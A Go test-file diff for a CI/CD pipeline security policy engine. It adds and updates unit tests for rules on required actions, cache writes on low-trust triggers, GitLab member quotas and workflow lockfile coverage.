-			t.Errorf("expected myorg/sast-scan to be flagged missing despite a lookalike fork ref, got findings %+v", findings)
-		}
+		// The lookalike fork satisfies nothing, so myorg/sast-scan stays in the
+		// first group's missing list.
+		assertOneMissingGroupsFinding(t, findings, "ISSUE-417", allMissing,
+			[][]string{
+				{"myorg/sast-scan", "myorg/policy/.github/workflows/policy.yml"},
+				{"myorg/full-security"},
+			},
+			"requiredAction", "required", "groupIndex")
 	})
 
 	t.Run("any satisfied group short-circuits the whole policy", func(t *testing.T) {
@@ -5769,7 +7680,7 @@ func TestIssue416_RequiredActionMissing(t *testing.T) {
 				},
 			},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -5787,7 +7698,7 @@ func TestIssue416_RequiredActionMissing(t *testing.T) {
 				{Name: "ci/lint", Uses: []ir.Action{{Uses: "actions/checkout@v4"}}},
 			},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, map[string]any{})
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, map[string]any{})
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -5870,15 +7781,14 @@ func TestIssue323_FindingsCarryStructuredEvidence(t *testing.T) {
 			want: map[string]string{"uses": "pypa/gh-action-pypi-publish@v1", "step": "Publish to PyPI"},
 		},
 		{
-			name: "ISSUE-705 unscoped cache restore carries uses",
+			name: "ISSUE-705 cache write on a low-trust trigger carries the cache mode",
 			pipeline: &ir.NormalizedPipeline{Provider: ir.ProviderGitHub, Jobs: []ir.Job{{
-				Name:     "publish",
-				Triggers: []string{"release"},
-				Uses:     []ir.Action{{Uses: "actions/cache@v4", Line: 10, Name: "Restore cache", With: map[string]any{"key": "build-cache"}}},
+				Name:      "triage/label",
+				Triggers:  []string{"issue_comment"},
+				CacheMode: &ir.CacheModeDecl{Value: "write", Effective: "write", Line: 7, Level: "job"},
 			}}},
-			cfg:  issue705DefaultConfig(),
 			code: "ISSUE-705",
-			want: map[string]string{"uses": "actions/cache@v4", "step": "Restore cache"},
+			want: map[string]string{"cacheMode": "write", "cacheModeLevel": "job"},
 		},
 		{
 			name: "ISSUE-706 dockerfile base carries image",
@@ -5948,7 +7858,7 @@ func TestIssue323_FindingsCarryStructuredEvidence(t *testing.T) {
 
 	for _, tc := range cases {
 		t.Run(tc.name, func(t *testing.T) {
-			findings, err := engine.Evaluate(context.Background(), tc.pipeline, tc.cfg)
+			findings, err := evaluateStrict(engine, context.Background(), tc.pipeline, tc.cfg)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -5986,7 +7896,7 @@ func TestIssue403_OutdatedIncludeIdentifiesOnTheIncludePath(t *testing.T) {
 			{Kind: "component", Source: "gitlab.example.com/components/sast/sast", Ref: "1.0.0", Current: "1.1.0"},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -6008,7 +7918,7 @@ func TestIssue402_AmbiguousIncludeIdentifiesOnTheIncludePath(t *testing.T) {
 			{Kind: "component", Source: "gitlab.example.com/components/sast/sast", Ref: "v1", RefIsAmbiguous: true},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -6048,7 +7958,7 @@ func TestUnresolvedImageGuardAbstains(t *testing.T) {
 		}
 	}
 
-	unresolvedFindings, err := engine.Evaluate(context.Background(), job(true), cfg)
+	unresolvedFindings, err := evaluateStrict(engine, context.Background(), job(true), cfg)
 	if err != nil {
 		t.Fatalf("evaluate unresolved: %v", err)
 	}
@@ -6058,7 +7968,7 @@ func TestUnresolvedImageGuardAbstains(t *testing.T) {
 		}
 	}
 
-	resolvedFindings, err := engine.Evaluate(context.Background(), job(false), cfg)
+	resolvedFindings, err := evaluateStrict(engine, context.Background(), job(false), cfg)
 	if err != nil {
 		t.Fatalf("evaluate resolved: %v", err)
 	}
@@ -6066,5 +7976,227 @@ func TestUnresolvedImageGuardAbstains(t *testing.T) {
 		if got := countCode(resolvedFindings, code); got == 0 {
 			t.Errorf("%s did not fire on the identical RESOLVED violation: the guard must never shield a literal reference", code)
 		}
+	}
+}
+
+func TestIssue507_ProjectMemberQuota(t *testing.T) {
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
+	}
+	counts := &ir.MemberCounts{Owners: 3, Maintainers: 1, Developers: 5, Total: 12}
+	known := &ir.NormalizedPipeline{Provider: ir.ProviderGitLab, ProjectMembersKnown: true, ProjectMembers: counts}
+
+	// Positive: owners above max, maintainers below min, developers inside
+	// their bounds, total exactly on its inclusive max. One finding per
+	// violated role, none for the compliant ones.
+	cfg := map[string]any{
+		"numberOfProjectMembersMustRespectQuota": map[string]any{
+			"ownerMax":      2,
+			"maintainerMin": 2,
+			"developerMin":  1,
+			"developerMax":  10,
+			"totalMax":      12,
+		},
+	}
+	findings, err := evaluateStrict(engine, context.Background(), known, cfg)
+	if err != nil {
+		t.Fatalf("evaluate: %v", err)
+	}
+	if got := countCode(findings, "ISSUE-507"); got != 2 {
+		t.Fatalf("expected 2 ISSUE-507 findings (owner above max, maintainer below min), got %d: %+v", got, findings)
+	}
+	assertSubjectKey(t, findings, "ISSUE-507", "role", []string{"maintainer", "owner"})
+
+	messageForRole := func(role string) (string, map[string]any) {
+		t.Helper()
+		for _, f := range findings {
+			if f.Code == "ISSUE-507" && f.Data["role"] == role {
+				return f.Message, f.Data
+			}
+		}
+		t.Fatalf("no ISSUE-507 finding for role %q", role)
+		return "", nil
+	}
+	ownerMsg, ownerData := messageForRole("owner")
+	if !strings.Contains(ownerMsg, "3 owners") || !strings.Contains(ownerMsg, "above the quota maximum of 2") {
+		t.Errorf("owner message must name the count and the exceeded maximum: %q", ownerMsg)
+	}
+	if ownerData["currentCount"] != json.Number("3") && ownerData["currentCount"] != 3 && ownerData["currentCount"] != float64(3) {
+		t.Errorf("currentCount = %v (%T), want 3", ownerData["currentCount"], ownerData["currentCount"])
+	}
+	if _, has := ownerData["authorizedMin"]; has {
+		t.Errorf("ownerMin is unset, so authorizedMin must be absent from the finding: %v", ownerData)
+	}
+	if v, has := ownerData["authorizedMax"]; !has || fmt.Sprint(v) != "2" {
+		t.Errorf("authorizedMax must be present and equal 2 when ownerMax is 2: %v", ownerData)
+	}
+	maintMsg, maintData := messageForRole("maintainer")
+	if v, has := maintData["authorizedMin"]; !has || fmt.Sprint(v) != "2" {
+		t.Errorf("authorizedMin must be present and equal 2 when maintainerMin is 2: %v", maintData)
+	}
+	if !strings.Contains(maintMsg, "1 maintainer,") || !strings.Contains(maintMsg, "below the quota minimum of 2") {
+		t.Errorf("maintainer message must read as the singular and name the minimum: %q", maintMsg)
+	}
+
+	// Total: the inclusive edge above is silent, one past it fires.
+	over := &ir.NormalizedPipeline{Provider: ir.ProviderGitLab, ProjectMembersKnown: true,
+		ProjectMembers: &ir.MemberCounts{Owners: 1, Maintainers: 2, Developers: 5, Total: 13}}
+	findings, err = evaluateStrict(engine, context.Background(), over, map[string]any{
+		"numberOfProjectMembersMustRespectQuota": map[string]any{"totalMax": 12},
+	})
+	if err != nil {
+		t.Fatalf("evaluate: %v", err)
+	}
+	if got := countCode(findings, "ISSUE-507"); got != 1 {
+		t.Fatalf("total 13 against totalMax 12: expected 1 finding, got %d", got)
+	}
+	assertSubjectKey(t, findings, "ISSUE-507", "role", []string{"total"})
+	totalMsg, _ := messageForRole("total")
+	if !strings.Contains(totalMsg, "13 members") || !strings.Contains(totalMsg, "above the quota maximum of 12") {
+		t.Errorf("total message must name the count and the exceeded maximum: %q", totalMsg)
+	}
+
+	// quota evaluates one configuration against one set of counts.
+	quota := func(c ir.MemberCounts, bounds map[string]any) []opaengine.Finding {
+		t.Helper()
+		p := &ir.NormalizedPipeline{Provider: ir.ProviderGitLab, ProjectMembersKnown: true, ProjectMembers: &c}
+		out, err := evaluateStrict(engine, context.Background(), p, map[string]any{"numberOfProjectMembersMustRespectQuota": bounds})
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		return out
+	}
+
+	// Min inclusive edge: exactly the minimum is silent.
+	if got := countCode(quota(ir.MemberCounts{Maintainers: 1, Total: 1}, map[string]any{"maintainerMin": 1}), "ISSUE-507"); got != 0 {
+		t.Fatalf("1 maintainer against maintainerMin 1 must be silent, got %d", got)
+	}
+
+	// min == max on one role: on the value is silent, one past fires once
+	// carrying both bounds.
+	if got := countCode(quota(ir.MemberCounts{Developers: 5, Total: 5}, map[string]any{"developerMin": 5, "developerMax": 5}), "ISSUE-507"); got != 0 {
+		t.Fatalf("5 developers against developerMin=developerMax=5 must be silent, got %d", got)
+	}
+	findings = quota(ir.MemberCounts{Developers: 6, Total: 6}, map[string]any{"developerMin": 5, "developerMax": 5})
+	if got := countCode(findings, "ISSUE-507"); got != 1 {
+		t.Fatalf("6 developers against developerMin=developerMax=5: expected 1 finding, got %d", got)
+	}
+	_, devData := messageForRole("developer")
+	if fmt.Sprint(devData["authorizedMin"]) != "5" || fmt.Sprint(devData["authorizedMax"]) != "5" {
+		t.Errorf("min == max finding must carry both bounds: %v", devData)
+	}
+
+	// ownerMax 0 is a real bound (no owners allowed), not an unset one.
+	findings = quota(ir.MemberCounts{Owners: 1, Total: 1}, map[string]any{"ownerMax": 0})
+	if got := countCode(findings, "ISSUE-507"); got != 1 {
+		t.Fatalf("1 owner against ownerMax 0: expected 1 finding, got %d", got)
+	}
+	if _, zeroData := messageForRole("owner"); fmt.Sprint(zeroData["authorizedMax"]) != "0" {
+		t.Errorf("authorizedMax must be present and equal 0: %v", zeroData)
+	}
+
+	// Inverted bounds (min > max; the platform does not validate them) with a
+	// count between them: one finding per role, the max finding wins.
+	findings = quota(ir.MemberCounts{Owners: 3, Total: 3}, map[string]any{"ownerMin": 5, "ownerMax": 2})
+	if got := countCode(findings, "ISSUE-507"); got != 1 {
+		t.Fatalf("inverted owner bounds must yield exactly 1 finding, got %d: %+v", got, findings)
+	}
+	invMsg, invData := messageForRole("owner")
+	if !strings.Contains(invMsg, "above the quota maximum of 2") {
+		t.Errorf("the max finding must win on inverted bounds: %q", invMsg)
+	}
+	if fmt.Sprint(invData["authorizedMax"]) != "2" || fmt.Sprint(invData["authorizedMin"]) != "5" {
+		t.Errorf("inverted-bounds finding must carry both bounds as set: %v", invData)
+	}
+
+	// Unset bounds assert nothing: an enabled block with no key is silent.
+	findings, err = evaluateStrict(engine, context.Background(), known, map[string]any{
+		"numberOfProjectMembersMustRespectQuota": map[string]any{},
+	})
+	if err != nil {
+		t.Fatalf("evaluate: %v", err)
+	}
+	if got := countCode(findings, "ISSUE-507"); got != 0 {
+		t.Fatalf("no bound set must produce no finding, got %d", got)
+	}
+
+	// Abstain: counts not known (unreadable listing, degraded lane) must not
+	// produce a verdict even when the zero counts would violate a minimum.
+	unknown := &ir.NormalizedPipeline{Provider: ir.ProviderGitLab, ProjectMembersKnown: false}
+	findings, err = evaluateStrict(engine, context.Background(), unknown, map[string]any{
+		"numberOfProjectMembersMustRespectQuota": map[string]any{"ownerMin": 1},
+	})
+	if err != nil {
+		t.Fatalf("evaluate: %v", err)
+	}
+	if got := countCode(findings, "ISSUE-507"); got != 0 {
+		t.Fatalf("unknown counts must abstain, got %d findings", got)
+	}
+
+	// Provider guard: the same input on GitHub is silent.
+	gh := &ir.NormalizedPipeline{Provider: ir.ProviderGitHub, ProjectMembersKnown: true, ProjectMembers: counts}
+	findings, err = evaluateStrict(engine, context.Background(), gh, cfg)
+	if err != nil {
+		t.Fatalf("evaluate: %v", err)
+	}
+	if got := countCode(findings, "ISSUE-507"); got != 0 {
+		t.Fatalf("a GitLab-only rule fired on GitHub: %d findings", got)
+	}
+}
+
+// TestIssue718_WorkflowLockfileMissingReference flags each remote action
+// the collector marked lockfileUnlisted, with the consequence the runner
+// gives it (getplumber-examples/github-actions-miscellaneous-knowledge,
+// test/2026-12-18-lockfile-local-actions): a step of the workflow stops
+// the run (50313074114), a step of a `./` composite fails it, with the
+// migration as the fix (50313071566), and so does one of a `$/` composite
+// (50313443673).
+func TestIssue718_WorkflowLockfileMissingReference(t *testing.T) {
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
+	}
+	cases := []struct {
+		name string
+		use  ir.Action
+		want string
+	}{
+		{"listed", ir.Action{Uses: "actions/checkout@v4", LockedByLockfile: true}, ""},
+		{"step of the workflow", ir.Action{Uses: "actions/setup-node@v4", Name: "Set up node", Line: 12, LockfileUnlisted: true},
+			`job "ci/build" uses "actions/setup-node@v4", which its workflow's lockfile entry does not list: the run does not start — run gh actions-lock`},
+		{"step of a ./ composite", ir.Action{Uses: "actions/github-script@v7", LockfileUnlisted: true, Nested: true, Via: []string{"./.github/actions/inner"}},
+			`job "ci/build" uses "actions/github-script@v7", which its workflow's lockfile entry does not list: the composite step fails, pulled in via ./.github/actions/inner — run gh actions-lock --migrate-local-actions`},
+		{"step of a $/ composite", ir.Action{Uses: "actions/github-script@v7", LockfileUnlisted: true, Nested: true, Via: []string{"$/.github/actions/inner"}},
+			`job "ci/build" uses "actions/github-script@v7", which its workflow's lockfile entry does not list: the composite step fails, pulled in via $/.github/actions/inner — run gh actions-lock`},
+		{"step of a ./ composite inside a $/ one", ir.Action{Uses: "actions/github-script@v7", LockfileUnlisted: true, Nested: true, Via: []string{"$/.github/actions/outer", "./.github/actions/inner"}},
+			`job "ci/build" uses "actions/github-script@v7", which its workflow's lockfile entry does not list: the composite step fails, pulled in via $/.github/actions/outer > ./.github/actions/inner — change uses: ./.github/actions/inner to $/.github/actions/inner in the composite that calls it, then run gh actions-lock`},
+		{"step of a ./ composite inside a ./ one", ir.Action{Uses: "actions/github-script@v7", LockfileUnlisted: true, Nested: true, Via: []string{"./.github/actions/outer", "./.github/actions/inner"}},
+			`job "ci/build" uses "actions/github-script@v7", which its workflow's lockfile entry does not list: the composite step fails, pulled in via ./.github/actions/outer > ./.github/actions/inner — change uses: ./.github/actions/inner to $/.github/actions/inner in the composite that calls it, then run gh actions-lock --migrate-local-actions`},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			p := &ir.NormalizedPipeline{Provider: ir.ProviderGitHub, Jobs: []ir.Job{{Name: "ci/build", OriginFile: ".github/workflows/ci.yml", Uses: []ir.Action{tc.use}}}}
+			findings, err := evaluateStrict(engine, context.Background(), p, nil)
+			if err != nil {
+				t.Fatalf("evaluate: %v", err)
+			}
+			var got []string
+			for _, f := range findings {
+				if f.Code == "ISSUE-718" {
+					if f.Severity != "medium" {
+						t.Errorf("severity = %q, want medium", f.Severity)
+					}
+					got = append(got, f.Message)
+				}
+			}
+			var want []string
+			if tc.want != "" {
+				want = []string{tc.want}
+			}
+			if !slices.Equal(got, want) {
+				t.Errorf("ISSUE-718 messages = %q, want %q", got, want)
+			}
+		})
 	}
 }
